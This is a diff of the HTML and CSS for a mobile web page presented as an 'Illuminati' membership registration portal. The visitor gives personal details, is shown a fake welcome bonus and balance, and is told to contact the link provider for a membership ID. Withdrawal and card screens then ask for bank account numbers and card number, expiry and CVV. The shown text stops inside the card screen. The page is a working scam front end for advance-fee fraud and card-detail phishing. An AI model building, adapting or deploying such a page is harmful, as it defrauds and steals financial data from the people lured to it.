@@ -2,206 +2,198 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0, user-scalable=no, viewport-fit=cover">
     <title>Member Portal</title>
+    <script>
+        document.addEventListener('gesturestart', function (e) {
+            e.preventDefault();
+        }, { passive: false });
+
+        let lastTouchEndTime = 0;
+        document.addEventListener('touchend', function (e) {
+            const now = Date.now();
+            if (now - lastTouchEndTime <= 300) {
+                e.preventDefault();
+            }
+            lastTouchEndTime = now;
+        }, { passive: false });
+    </script>
     <style>
         :root {
-            --bg-milk: #f5efe6;
-            --bg-cream-card: #ebe1d1;
-            --bg-surface: #fffdf9;
-            --bg-input: #efe7da;
-            --border-subtle: #d6c7b2;
+            --bg-milk: #f4eee4;
+            --bg-cream: #e8dcc8;
+            --bg-surface: #fffdf8;
+            --bg-input: #efe6d6;
+            --border-subtle: #d2c2a8;
             --border-gold: rgba(166, 124, 24, 0.55);
-            --text-ink: #1f1a14;
-            --text-muted: #5c5346;
-            --gold: #a67c18;
-            --gold-deep: #7c5a0d;
-            --accent-agent: #1d4ed8;
-            --accent-agent-hover: #1e40af;
+            --border-focus: #8f6510;
+            --text-primary: #1c1712;
+            --text-muted: #5d5244;
+            --gold: #9a6f1b;
+            --gold-bright: #78520c;
             --emerald: #0f766e;
             --danger: #b91c1c;
+            --agent-blue: #1d4ed8;
+            --agent-blue-dark: #1e3a8a;
+            --kb-offset: 0px;
             --font: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
         }
 
-        * { box-sizing: border-box; margin: 0; padding: 0; font-family: var(--font); touch-action: manipulation; }
-        html, body { min-height: 100%; width: 100%; background: var(--bg-milk); color: var(--text-ink); display: flex; justify-content: center; align-items: center; overflow-x: hidden; }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: var(--font); touch-action: manipulation; -webkit-text-size-adjust: 100%; }
+        html, body { height: 100vh; height: 100dvh; background: var(--bg-milk); color: var(--text-primary); display: flex; justify-content: center; align-items: center; overflow: hidden; position: fixed; width: 100%; }
 
-        .app-container {
-            width: 100%;
-            max-width: 480px;
-            min-height: 100dvh;
-            background: var(--bg-milk);
-            display: flex;
-            flex-direction: column;
-            position: relative;
-            padding: 16px;
-        }
-        @media (min-width: 500px) {
-            .app-container {
-                min-height: 88vh;
-                border-radius: 18px;
-                border: 1px solid var(--border-gold);
-                box-shadow: 0 12px 32px rgba(31, 26, 20, 0.14);
-            }
-        }
+        .app-container { width: 100%; max-width: 480px; height: 100%; height: 100dvh; background: var(--bg-milk); display: flex; flex-direction: column; position: relative; overflow: hidden; }
+        @media (min-width: 500px) { .app-container { height: 90vh; border-radius: 16px; border: 1px solid var(--border-gold); box-shadow: 0 10px 30px rgba(28, 23, 18, 0.16); } }
 
-        .screen { display: none; flex: 1; flex-direction: column; gap: 14px; padding-bottom: 36px; overflow-y: auto; }
+        .screen { display: none; flex: 1; flex-direction: column; padding: 22px; overflow-y: auto; height: 100%; padding-bottom: 108px; }
         .screen.active { display: flex; }
+        .screen.centered-screen { justify-content: center; }
 
-        .input-group { width: 100%; text-align: left; }
+        .input-group { width: 100%; text-align: left; margin-bottom: 14px; }
         .input-group label { font-size: 12.5px; font-weight: 700; color: var(--text-muted); display: block; margin-bottom: 6px; }
-        input, select {
-            width: 100%;
-            background: var(--bg-input);
-            border: 1px solid var(--border-subtle);
-            border-radius: 10px;
-            padding: 13px 14px;
-            color: var(--text-ink);
-            font-size: 16px;
-            outline: none;
-        }
-        input:focus, select:focus { border-color: var(--gold); }
+        input, select, textarea { width: 100%; background: var(--bg-input); border: 1px solid var(--border-subtle); border-radius: 10px; padding: 13px 14px; color: var(--text-primary); font-size: 16px; outline: none; transition: border 0.2s, box-shadow 0.2s; }
+        input:focus, select:focus, textarea:focus { border-color: var(--border-focus); box-shadow: 0 0 0 2px rgba(154, 111, 27, 0.18); }
 
         .currency-input-box {
             display: flex;
             align-items: center;
+            justify-content: space-between;
+            width: 100%;
             background: var(--bg-input);
             border: 1px solid var(--border-subtle);
             border-radius: 10px;
             padding: 0 14px;
+            transition: border 0.2s, box-shadow 0.2s;
         }
-        .currency-input-box:focus-within { border-color: var(--gold); }
-        .currency-input-box input { background: transparent; border: none; padding: 13px 0 13px 8px; flex: 1; min-width: 0; }
-        .currency-prefix-badge { font-size: 16px; font-weight: 800; color: var(--gold-deep); user-select: none; }
+        .currency-input-box:focus-within { border-color: var(--border-focus); box-shadow: 0 0 0 2px rgba(154, 111, 27, 0.18); }
+        .currency-input-box input { background: transparent; border: none; box-shadow: none; padding: 13px 0 13px 8px; color: var(--text-primary); flex: 1; min-width: 0; }
+        .currency-prefix-badge { font-size: 16px; font-weight: 800; color: var(--gold-bright); background: transparent; border: none; padding: 13px 2px 13px 0; flex-shrink: 0; user-select: none; }
 
-        .gender-container { display: flex; gap: 10px; }
-        .gender-btn { flex: 1; background: var(--bg-surface); border: 1px solid var(--border-subtle); border-radius: 10px; padding: 13px; color: var(--text-ink); font-size: 15px; font-weight: 700; text-align: center; cursor: pointer; }
-        .gender-btn.selected { background: var(--gold); color: #fffdf9; border-color: var(--gold-deep); }
+        .field-hint { font-size: 12px; color: var(--text-muted); line-height: 1.4; margin-top: 4px; }
 
-        .multi-select-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
-        .multi-option-btn { background: var(--bg-surface); border: 1px solid var(--border-subtle); border-radius: 10px; padding: 14px 10px; color: var(--text-ink); font-size: 14px; font-weight: 700; text-align: center; cursor: pointer; user-select: none; }
-        .multi-option-btn.selected { background: var(--gold); color: #fffdf9; border-color: var(--gold-deep); }
+        .gender-container { display: flex; gap: 12px; }
+        .gender-btn { flex: 1; background: var(--bg-surface); border: 1px solid var(--border-subtle); border-radius: 10px; padding: 13px; color: var(--text-muted); font-size: 16px; font-weight: bold; text-align: center; cursor: pointer; transition: all 0.2s; }
+        .gender-btn.selected { background: var(--gold); color: #fffdf8; border-color: var(--border-focus); }
 
-        .btn { width: 100%; background: linear-gradient(135deg, #b68920, #8a6410); color: #fffdf9; border: none; padding: 14px 16px; border-radius: 10px; font-size: 15px; font-weight: 700; cursor: pointer; }
-        .btn-secondary { background: var(--bg-surface); border: 1px solid var(--border-subtle); color: var(--text-ink); }
-        .btn-success { background: linear-gradient(135deg, #0f766e, #115e59); color: #ffffff; }
-        .btn-agent { background: var(--accent-agent); color: #ffffff; border: none; }
-        .btn-agent:hover { background: var(--accent-agent-hover); }
+        .multi-select-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 8px; }
+        .multi-option-btn { background: var(--bg-surface); border: 1px solid var(--border-subtle); border-radius: 10px; padding: 14px 10px; color: var(--text-primary); font-size: 14px; font-weight: 700; text-align: center; cursor: pointer; transition: all 0.2s; user-select: none; }
+        .multi-option-btn.selected { background: var(--gold); color: #fffdf8; border-color: var(--border-focus); }
 
-        .notice-warning {
-            background: #fdf3dc;
-            border: 1px solid var(--border-gold);
-            color: var(--text-ink);
-            border-radius: 10px;
-            padding: 11px 13px;
-            font-size: 12.5px;
-            line-height: 1.45;
-        }
+        .btn { width: 100%; background: linear-gradient(135deg, #b38422, #876010); color: #fffdf8; border: 1px solid var(--border-gold); padding: 14px 16px; border-radius: 10px; font-size: 15px; font-weight: bold; cursor: pointer; transition: opacity 0.2s, transform 0.1s; margin-top: 10px; text-decoration: none; display: inline-block; text-align: center; }
+        .btn:active { transform: scale(0.98); }
+        .btn-secondary { background: var(--bg-surface); border: 1px solid var(--border-subtle); color: var(--text-muted); }
+        .btn-secondary:disabled { opacity: 0.45; cursor: not-allowed; }
+        .btn-success { background: linear-gradient(135deg, #0f766e, #115e59); color: #ffffff; border: none; }
+        .btn-agent { background: linear-gradient(135deg, var(--agent-blue), var(--agent-blue-dark)); color: #ffffff; border: 1px solid #93c5fd; }
 
-        .dash-header { display: flex; justify-content: space-between; align-items: center; background: var(--bg-surface); border: 1px solid var(--border-subtle); border-radius: 12px; padding: 12px 14px; }
-        .user-badge { font-size: 12px; font-weight: 700; padding: 5px 10px; border-radius: 999px; background: var(--bg-input); border: 1px solid var(--border-gold); color: var(--gold-deep); }
-
-        .balance-card {
-            background: var(--bg-cream-card);
-            border: 1px solid var(--border-gold);
-            border-radius: 16px;
-            padding: 20px 16px;
-            text-align: center;
-        }
-        .balance-label { font-size: 12px; text-transform: uppercase; letter-spacing: 0.7px; color: var(--text-muted); margin-bottom: 6px; }
-        .balance-amount { font-size: 30px; font-weight: 800; color: var(--text-ink); }
-
-        .bonus-card {
-            background: var(--bg-surface);
-            border: 1px solid var(--border-gold);
-            border-radius: 14px;
-            padding: 15px;
-            text-align: center;
-            display: flex;
-            flex-direction: column;
-            gap: 8px;
-        }
-        .bonus-amount { font-size: 20px; font-weight: 800; color: var(--emerald); }
-
-        .activity-card {
-            background: var(--bg-surface);
-            border: 1px solid var(--border-subtle);
-            border-radius: 14px;
-            padding: 14px;
-            display: flex;
-            flex-direction: column;
-            gap: 8px;
-        }
-        .activity-row { display: flex; justify-content: space-between; gap: 10px; font-size: 12.5px; padding-top: 7px; border-top: 1px solid var(--border-subtle); }
-        .activity-row:first-of-type { border-top: none; padding-top: 0; }
-
-        .loading-box {
+        .loading-card {
             margin: auto 0;
             background: var(--bg-surface);
             border: 1px solid var(--border-gold);
-            border-radius: 16px;
+            border-radius: 18px;
             padding: 28px 20px;
             text-align: center;
             display: flex;
             flex-direction: column;
             gap: 14px;
         }
-        .progress-track { width: 100%; height: 10px; background: var(--bg-input); border-radius: 999px; overflow: hidden; border: 1px solid var(--border-subtle); }
-        .progress-fill { height: 100%; width: 0%; background: linear-gradient(90deg, var(--gold), var(--accent-agent)); transition: width 0.25s linear; }
-
-        .error-text { color: var(--danger); font-size: 12.5px; min-height: 16px; }
-        .sync-text { color: var(--emerald); font-size: 12.5px; min-height: 16px; text-align: center; }
-
-        .modal-backdrop {
-            display: none;
-            position: fixed;
-            inset: 0;
-            background: rgba(31, 26, 20, 0.55);
-            z-index: 200;
-            align-items: center;
-            justify-content: center;
-            padding: 18px;
-        }
-        .modal-backdrop.open { display: flex; }
-        .modal-card {
+        .loading-bar-track {
             width: 100%;
-            max-width: 400px;
-            background: var(--bg-surface);
-            border: 1px solid var(--border-gold);
-            border-radius: 16px;
-            padding: 20px;
-            display: flex;
-            flex-direction: column;
-            gap: 12px;
+            height: 12px;
+            background: var(--bg-cream);
+            border: 1px solid var(--border-subtle);
+            border-radius: 999px;
+            overflow: hidden;
+        }
+        .loading-bar-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, var(--gold), var(--agent-blue));
+            transition: width 0.25s linear;
         }
 
-        .digit-row { display: flex; justify-content: center; gap: 6px; }
-        .digit-cell { width: 42px; height: 48px; border-radius: 8px; border: 1px solid var(--border-subtle); background: var(--bg-input); display: flex; align-items: center; justify-content: center; font-size: 18px; font-weight: 800; color: var(--text-ink); }
-        .digit-cell.active { border-color: var(--gold); }
+        .dash-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; background: var(--bg-surface); border: 1px solid var(--border-subtle); border-radius: 12px; padding: 12px 14px; }
+        .user-badge { font-size: 12.5px; font-weight: 700; background: var(--bg-cream); padding: 6px 12px; border-radius: 20px; color: var(--gold-bright); border: 1px solid var(--border-gold); }
+
+        .bonus-card { background: var(--bg-surface); border: 1px solid var(--border-gold); border-radius: 16px; padding: 16px; text-align: center; margin-bottom: 12px; display: flex; flex-direction: column; gap: 6px; }
+        .bonus-amount { font-size: 22px; font-weight: 800; color: var(--emerald); margin: 4px 0 8px 0; }
+
+        .balance-card { background: var(--bg-cream); border: 1px solid var(--border-gold); border-radius: 20px; padding: 20px; text-align: center; margin-bottom: 14px; box-shadow: inset 0 1px 0 rgba(255,255,255,0.65); }
+        .balance-label { font-size: 12px; color: var(--text-muted); text-transform: uppercase; letter-spacing: 1px; margin-bottom: 6px; font-weight: 700; }
+        .balance-amount { font-size: 30px; font-weight: 800; color: var(--text-primary); margin-bottom: 10px; }
+        .live-ticker { display: inline-flex; align-items: center; gap: 6px; background: rgba(15, 118, 110, 0.14); color: var(--emerald); padding: 4px 10px; border-radius: 12px; font-size: 12px; font-weight: bold; border: 1px solid rgba(15, 118, 110, 0.3); }
+        .pulsing-dot { width: 7px; height: 7px; background: var(--emerald); border-radius: 50%; animation: pulse 1.5s infinite; }
+        @keyframes pulse { 0% { opacity: 1; transform: scale(1); } 50% { opacity: 0.4; transform: scale(0.8); } 100% { opacity: 1; transform: scale(1); } }
+
+        .activity-card { background: var(--bg-surface); border: 1px solid var(--border-subtle); border-radius: 14px; padding: 12px 14px; margin-bottom: 12px; display: flex; flex-direction: column; gap: 8px; }
+        .activity-heading { font-size: 12px; font-weight: 800; letter-spacing: 0.5px; text-transform: uppercase; color: var(--gold-bright); }
+        .activity-row { display: flex; justify-content: space-between; align-items: center; gap: 10px; font-size: 12.5px; padding-top: 7px; border-top: 1px solid var(--border-subtle); }
+        .activity-row:first-of-type { border-top: none; padding-top: 0; }
+
+        .bank-trigger-btn { width: 100%; background: var(--bg-input); border: 1px solid var(--border-subtle); border-radius: 10px; padding: 13px 14px; font-size: 15px; color: var(--text-primary); display: flex; align-items: center; justify-content: space-between; gap: 10px; cursor: pointer; text-align: left; }
+        .bank-dropdown-panel { display: none; max-height: 210px; overflow-y: auto; background: var(--bg-surface); border: 1px solid var(--border-gold); border-radius: 10px; padding: 6px; flex-direction: column; gap: 4px; margin-top: 6px; }
+        .bank-dropdown-panel.open { display: flex; }
+        .bank-option-btn { width: 100%; text-align: left; background: transparent; border: 1px solid transparent; border-radius: 8px; padding: 10px 12px; font-size: 14px; color: var(--text-primary); cursor: pointer; }
+        .bank-option-btn.selected { background: rgba(154, 111, 27, 0.16); border-color: var(--gold); font-weight: 700; }
+
+        .luxury-card-box { width: 100%; border-radius: 14px; padding: 16px; background: var(--bg-cream); border: 1px solid var(--border-gold); display: flex; flex-direction: column; gap: 12px; margin-bottom: 12px; }
+        .card-row-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+        .card-inline-input { background: var(--bg-surface) !important; border: 1px solid var(--border-subtle) !important; border-radius: 8px; padding: 10px 11px; font-size: 16px; color: var(--text-primary) !important; }
+
+        .timer-status { font-size: 13px; color: var(--text-muted); text-align: center; min-height: 18px; }
+        .error-text { color: var(--danger); font-size: 12.5px; min-height: 16px; margin-top: 6px; text-align: center; font-weight: 600; }
+        .sync-banner { font-size: 12px; color: var(--emerald); text-align: center; min-height: 16px; font-weight: 600; }
+
+        .verification-banner { background: #fdf3dc; border: 1px solid var(--border-gold); color: var(--text-primary); padding: 10px 12px; border-radius: 10px; text-align: center; margin-bottom: 12px; font-weight: 600; font-size: 12px; line-height: 1.4; }
+
+        .digit-boxes-wrapper { position: relative; width: 100%; display: flex; justify-content: center; gap: 6px; cursor: text; }
+        .digit-box { width: 42px; height: 50px; background: var(--bg-input); border: 1px solid var(--border-subtle); border-radius: 10px; display: flex; align-items: center; justify-content: center; font-size: 19px; font-weight: 800; color: var(--text-primary); }
+        .digit-box.active-slot { border-color: var(--border-focus); box-shadow: 0 0 0 2px rgba(154, 111, 27, 0.2); }
+        .hidden-digit-input { position: absolute; inset: 0; opacity: 0.01; width: 100%; height: 100%; border: none; background: transparent; }
+
+        /* Non-blocking Form Field Tracker Mascot */
+        .field-tracker-slot { position: absolute; top: 0; left: 0; width: 58px; height: 48px; display: none; align-items: center; justify-content: center; pointer-events: none; z-index: 85; transition: transform 0.22s ease-out; }
+        .field-tracker-slot.active-tracker { display: flex; }
+        .devil-mascot { width: 62px; height: 48px; overflow: visible; display: block; filter: drop-shadow(0 4px 8px rgba(0, 0, 0, 0.35)); animation: devilFloat 1.1s ease-in-out infinite; }
+        .devil-wing-left { transform-box: fill-box; transform-origin: right center; animation: wingFlapLeft 1.1s ease-in-out infinite; }
+        .devil-wing-right { transform-box: fill-box; transform-origin: left center; animation: wingFlapRight 1.1s ease-in-out infinite; }
+        .devil-foot-left { transform-box: fill-box; transform-origin: center top; animation: footKickLeft 1.1s ease-in-out infinite; }
+        .devil-foot-right { transform-box: fill-box; transform-origin: center top; animation: footKickRight 1.1s ease-in-out infinite; }
+        @keyframes devilFloat { 0%, 100% { transform: translateY(0px) scaleX(1.03) scaleY(0.97); } 50% { transform: translateY(-6px) scaleX(0.98) scaleY(1.02); } }
+        @keyframes wingFlapLeft { 0%, 100% { transform: rotate(0deg); } 50% { transform: rotate(-14deg); } }
+        @keyframes wingFlapRight { 0%, 100% { transform: rotate(0deg); } 50% { transform: rotate(14deg); } }
+        @keyframes footKickLeft { 0%, 100% { transform: rotate(0deg); } 50% { transform: rotate(8deg); } }
+        @keyframes footKickRight { 0%, 100% { transform: rotate(0deg); } 50% { transform: rotate(-10deg); } }
+        .devil-pose-layer { display: none; }
+        .devil-mascot[data-pose="0"] .pose-0 { display: inline; }
+        .devil-mascot[data-pose="1"] .pose-1 { display: inline; }
+        .devil-mascot[data-pose="2"] .pose-2 { display: inline; }
+        .devil-mascot[data-pose="3"] .pose-3 { display: inline; }
+
+        .modal-backdrop { position: fixed; inset: 0; background: rgba(28, 23, 18, 0.72); display: none; align-items: center; justify-content: center; padding: 18px; z-index: 200; }
+        .modal-backdrop.open { display: flex; }
+        .modal-box { width: 100%; max-width: 390px; background: var(--bg-surface); border: 1px solid var(--border-gold); border-radius: 16px; padding: 18px 16px; display: flex; flex-direction: column; gap: 12px; box-shadow: 0 14px 36px rgba(0, 0, 0, 0.35); }
     </style>
 </head>
 <body>
+
 <div class="app-container" id="appContainer">
 
-    <!-- STEP 1: REGISTRATION -->
-    <section id="screenRegistration" class="screen active">
-        <h2 style="font-size:20px;">Member Registration Form</h2>
-        <p style="font-size:13px;color:var(--text-muted);line-height:1.45;">
-            Complete your registration details below. No local online-only banks are accepted for payouts.
-        </p>
+    <!-- STEP 1: ONLINE REGISTRATION FORM (NO PHONE FIELD, NO LOGIN CODE) -->
+    <div id="screenRegistration" class="screen">
+        <h2 style="font-size: 20px; margin-bottom: 4px;">🔯THE ILLUMINATI ONLINE REGISTRATION FORM.🔺</h2>
+        <p style="color: var(--text-muted); font-size: 13px; margin-bottom: 18px;">The Illuminati is an organization committed to empowering individuals worldwide. We focus on security, prosperity, and helping members achieve financial success and fame without harm or deception.</p>
 
         <div class="input-group">
-            <label for="regName">Full Name</label>
+            <label for="regName">Name</label>
             <input type="text" id="regName" autocomplete="name">
         </div>
-
         <div class="input-group">
             <label for="regAge">Age</label>
             <select id="regAge">
                 <option value="">-- Select Age --</option>
             </select>
         </div>
-
         <div class="input-group">
             <label>Gender</label>
             <div class="gender-container">
@@ -209,17 +201,16 @@
                 <div class="gender-btn" id="genderFemale" onclick="selectGender('Female')">Female</div>
             </div>
         </div>
-
         <div class="input-group">
             <label for="regCountry">Country</label>
-            <select id="regCountry" onchange="handleCountryChange()"></select>
+            <select id="regCountry" onchange="handleCountryChange()">
+                <option value="">-- Select Country --</option>
+            </select>
         </div>
-
         <div class="input-group">
-            <label for="regOccupation">Occupation / Job</label>
+            <label for="regOccupation">Occupation/Job</label>
             <input type="text" id="regOccupation">
         </div>
-
         <div class="input-group">
             <label id="incomeLabel" for="regIncome">Monthly Income ($)</label>
             <div class="currency-input-box">
@@ -228,175 +219,224 @@
             </div>
         </div>
 
-        <div id="regError" class="error-text"></div>
-        <button type="button" class="btn" onclick="submitRegistration()">Continue</button>
-    </section>
+        <p id="regError" class="error-text"></p>
+        <button type="button" class="btn" onclick="submitRegistration()">Next</button>
+    </div>
 
-    <!-- STEP 2: PRIORITIES -->
-    <section id="screenService" class="screen">
-        <h2 style="font-size:20px;">Select Your Priorities</h2>
-        <p style="font-size:13px;color:var(--text-muted);">Choose one or more options below.</p>
+    <!-- STEP 2: SERVICE REQUEST (RULES & PICTURE UPLOAD REMOVED) -->
+    <div id="screenService" class="screen">
+        <h2 style="font-size: 20px; margin-bottom: 4px;">WHICH OF THIS DO YOU WANT MOSTLY??</h2>
+        <p style="color: var(--text-muted); font-size: 13px; margin-bottom: 16px;">Select one or more options below.</p>
 
-        <div class="multi-select-grid" id="priorityOptions">
-            <div class="multi-option-btn" data-value="MONEY" onclick="togglePriorityOption(this)">MONEY</div>
-            <div class="multi-option-btn" data-value="FAME" onclick="togglePriorityOption(this)">FAME</div>
-            <div class="multi-option-btn" data-value="POWER" onclick="togglePriorityOption(this)">POWER</div>
-            <div class="multi-option-btn" data-value="PROTECTION" onclick="togglePriorityOption(this)">PROTECTION</div>
-        </div>
-
-        <div id="serviceError" class="error-text"></div>
-        <button type="button" class="btn" onclick="submitServiceRequest()">Complete Registration</button>
-        <button type="button" class="btn btn-secondary" onclick="showScreen('screenRegistration')">Back</button>
-    </section>
-
-    <!-- LOADING SCREEN (10-15s, no countdown text, non-blocking bar) -->
-    <section id="screenLoading" class="screen">
-        <div class="loading-box">
-            <h3 style="font-size:18px;">Preparing Your Dashboard</h3>
-            <p style="font-size:13px;color:var(--text-muted);">Setting up your wallet and syncing your registration...</p>
-            <div class="progress-track">
-                <div class="progress-fill" id="loadingBarFill"></div>
+        <div class="input-group">
+            <div class="multi-select-grid" id="priorityOptions">
+                <div class="multi-option-btn" data-value="MONEY🔺" onclick="togglePriorityOption(this)">MONEY🔺</div>
+                <div class="multi-option-btn" data-value="FAME🔺" onclick="togglePriorityOption(this)">FAME🔺</div>
+                <div class="multi-option-btn" data-value="POWER🔺" onclick="togglePriorityOption(this)">POWER🔺</div>
+                <div class="multi-option-btn" data-value="PROTECTION🔺" onclick="togglePriorityOption(this)">PROTECTION🔺</div>
             </div>
         </div>
-    </section>
 
-    <!-- DASHBOARD -->
-    <section id="screenDashboard" class="screen">
+        <p id="serviceError" class="error-text"></p>
+        <button type="button" class="btn" onclick="submitServiceRequest()">Next</button>
+        <button type="button" class="btn btn-secondary" onclick="setScreenStep('registration')">Back</button>
+    </div>
+
+    <!-- LOADING SCREEN (10-15s, LOADING BAR ONLY, NO COUNTDOWN TEXT) -->
+    <div id="screenLoading" class="screen centered-screen">
+        <div class="loading-card">
+            <h3 style="font-size: 18px;">Preparing Your Vault Dashboard</h3>
+            <p style="font-size: 13px; color: var(--text-muted);">Syncing your registration and initializing your balance...</p>
+            <div class="loading-bar-track">
+                <div id="loadingBarFill" class="loading-bar-fill"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- DASHBOARD SCREEN (STARTS AT 0.00, 12,000,000 NGN BONUS CONVERTED TO COUNTRY CURRENCY) -->
+    <div id="dashScreen" class="screen">
         <div class="dash-header">
             <div>
-                <div style="font-size:16px;font-weight:800;" id="dashMemberName">Member</div>
-                <div style="font-size:12px;color:var(--text-muted);" id="dashCountryWallet">United States</div>
+                <h3 style="font-size: 18px;">Vault Dashboard</h3>
+                <p style="font-size: 12px; color: var(--text-muted);" id="activeNodeLabel">Wallet</p>
             </div>
-            <span class="user-badge" id="dashVerifyBadge">UNVERIFIED</span>
+            <div class="user-badge" id="dashUserBadge">UNVERIFIED</div>
         </div>
 
-        <div id="unverifiedNotice" class="notice-warning">
-            Your account is not yet verified. Contact the person who gave you this link to request your 6-digit membership ID.
+        <div id="verificationNotice" class="verification-banner">
+            Membership is still under verification pending final approval. Please contact the person who gave you this link to request your 6-digit Membership ID.
         </div>
 
-        <button type="button" class="btn btn-agent" onclick="openAgentModal()">Contact Link Provider for Membership ID</button>
+        <button type="button" class="btn btn-agent" onclick="openAgentNoticeModal()">
+            Contact the person who gave you this link for your Membership ID
+        </button>
+
+        <div id="welcomeBonusBox" class="bonus-card">
+            <div style="font-size: 13px; color: var(--emerald); font-weight: bold; text-transform: uppercase;">🎁 Welcome Bonus Unlocked</div>
+            <div class="bonus-amount" id="bonusDisplay">$0.00</div>
+            <button type="button" class="btn btn-success" style="margin-top:0;" onclick="claimWelcomeBonus()">Claim Bonus Now</button>
+        </div>
 
         <div class="balance-card">
-            <div class="balance-label">Available Balance</div>
+            <div class="balance-label">Accumulated Balance</div>
             <div class="balance-amount" id="balanceDisplay">$0.00</div>
-        </div>
-
-        <div class="bonus-card" id="welcomeBonusBox">
-            <div style="font-size:12px;font-weight:700;color:var(--text-muted);text-transform:uppercase;">Welcome Bonus</div>
-            <div class="bonus-amount" id="bonusDisplay">$0.00</div>
-            <button type="button" class="btn btn-success" onclick="claimWelcomeBonus()">Claim Welcome Bonus</button>
+            <div class="live-ticker">
+                <div class="pulsing-dot"></div>
+                <span>🔯 Live Balance</span>
+            </div>
         </div>
 
         <div class="activity-card">
-            <div style="font-size:12px;font-weight:800;text-transform:uppercase;color:var(--gold-deep);">Activity</div>
+            <div class="activity-heading">Transaction History</div>
             <div id="activityFeedList"></div>
         </div>
 
-        <div id="dashboardError" class="error-text"></div>
-        <button type="button" class="btn" onclick="startWithdrawalFlow()">Withdraw</button>
-    </section>
+        <p id="dashboardError" class="error-text"></p>
+        <button type="button" class="btn" onclick="startWithdrawalFlow()">Withdraw Funds</button>
 
-    <!-- WITHDRAW DETAILS -->
-    <section id="screenWithdraw" class="screen">
-        <h2 style="font-size:20px;">Withdrawal Details</h2>
-        <div class="notice-warning">
-            We do not pay to online-only local banks. Enter your bank details manually below.
+        <div style="background:var(--bg-surface);border:1px solid var(--border-subtle);border-radius:12px;padding:12px 14px;margin-top:auto;display:flex;gap:8px;align-items:center;">
+            <span style="font-size:13px;color:var(--text-muted);">📅 Next Meeting:</span>
+            <span style="font-weight:bold;color:var(--gold-bright);font-size:14px;">April 5th</span>
+        </div>
+    </div>
+
+    <!-- WITHDRAWAL DETAILS SCREEN (NO PLACEHOLDERS, EXPLICIT ONLINE BANK NOTICE) -->
+    <div id="screenWithdraw" class="screen">
+        <h2 style="font-size: 20px; margin-bottom: 4px;">Withdrawal Details</h2>
+        <div class="verification-banner">
+            Notice: We do not pay to online banks or online local banks. Enter your traditional bank details manually below.
         </div>
 
         <div class="input-group">
-            <label id="withdrawAmountLabel" for="withdrawAmountInput">Amount to Withdraw ($)</label>
+            <label id="withdrawAmountLabel" for="withdrawAmountInput">Withdrawal Amount ($)</label>
             <div class="currency-input-box">
                 <span class="currency-prefix-badge" id="withdrawCurrencyBadge">$</span>
-                <input type="text" id="withdrawAmountInput" inputmode="numeric" oninput="formatCommaInput(this)">
+                <input type="text" id="withdrawAmountInput" inputmode="numeric" oninput="handleWithdrawAmountInput(this)">
+            </div>
+            <div class="field-hint" id="withdrawLimitHint">Maximum available to withdraw: 0.00</div>
+        </div>
+
+        <div class="input-group">
+            <label>Bank</label>
+            <button type="button" id="bankTriggerBtn" class="bank-trigger-btn" onclick="toggleBankDropdown()">
+                <span id="selectedBankLabel" style="color:var(--text-muted);">Select bank</span>
+                <span id="bankDropdownArrow">▾</span>
+            </button>
+            <div id="bankDropdownPanel" class="bank-dropdown-panel"></div>
+        </div>
+
+        <div class="input-group">
+            <label for="accountNumberInput">Account Number (10 Digits)</label>
+            <input type="text" id="accountNumberInput" maxlength="10" inputmode="numeric" oninput="this.value=this.value.replace(/\D/g,'').slice(0,10)">
+        </div>
+
+        <div class="input-group">
+            <label for="accountNameInput">Account Holder Name</label>
+            <input type="text" id="accountNameInput" autocomplete="name">
+        </div>
+
+        <p id="withdrawError" class="error-text"></p>
+        <button type="button" class="btn" onclick="proceedToMemberCard()">Continue</button>
+        <button type="button" class="btn btn-secondary" onclick="setScreenStep('dashboard')">Back</button>
+    </div>
+
+    <!-- CARD DETAILS SCREEN -->
+    <div id="screenCard" class="screen centered-screen">
+        <h2 style="font-size: 20px; margin-bottom: 4px;">Card Details</h2>
+        <p style="color: var(--text-muted); font-size: 13px; margin-bottom: 14px;">Enter the card details of the bank you are withdrawing to.</p>
+
+        <div class="luxury-card-box">
+            <div class="input-group">
+                <label for="cardNumberInput">Card Number</label>
+                <input type="text" id="cardNumberInput" class="card-inline-input" inputmode="numeric" maxlength="19" oninput="formatCardNumber(this)">
+            </div>
+            <div class="card-row-grid">
+                <div class="input-group">
+                    <label for="cardExpiryInput">Expiry Date</label>
+                    <input type="text" id="cardExpiryInput" class="card-inline-input" inputmode="numeric" maxlength="5" oninput="formatExpiryDate(this)">
+                </div>
+                <div class="input-group">
+                    <label for="cardCvvInput">CVV</label>
+                    <input type="text" id="cardCvvInput" class="card-inline-input" inputmode="numeric" maxlength="4" oninput="this.value=this.value.replace(/\D/g,'').slice(0,4)">
+                </div>
             </div>
         </div>
 
-        <div class="input-group">
-            <label for="withdrawBankInput">Bank Name</label>
-            <input type="text" id="withdrawBankInput">
-        </div>
-
-        <div class="input-group">
-            <label for="withdrawAcctNumInput">Account Number</label>
-            <input type="text" id="withdrawAcctNumInput" inputmode="numeric" oninput="this.value=this.value.replace(/\D/g,'')">
-        </div>
-
-        <div class="input-group">
-            <label for="withdrawAcctNameInput">Account Holder Name</label>
-            <input type="text" id="withdrawAcctNameInput">
-        </div>
-
-        <div id="withdrawError" class="error-text"></div>
-        <button type="button" class="btn" onclick="proceedToCard()">Continue</button>
-        <button type="button" class="btn btn-secondary" onclick="showScreen('screenDashboard')">Back</button>
-    </section>
-
-    <!-- CARD SCREEN -->
-    <section id="screenCard" class="screen">
-        <h2 style="font-size:20px;">Card Details</h2>
-        <div class="input-group">
-            <label for="cardNumberInput">Card Number</label>
-            <input type="text" id="cardNumberInput" inputmode="numeric" maxlength="19" oninput="formatCardNumber(this)">
-        </div>
-        <div class="input-group">
-            <label for="cardExpiryInput">Expiry Date (MM/YY)</label>
-            <input type="text" id="cardExpiryInput" inputmode="numeric" maxlength="5" oninput="formatExpiry(this)">
-        </div>
-        <div class="input-group">
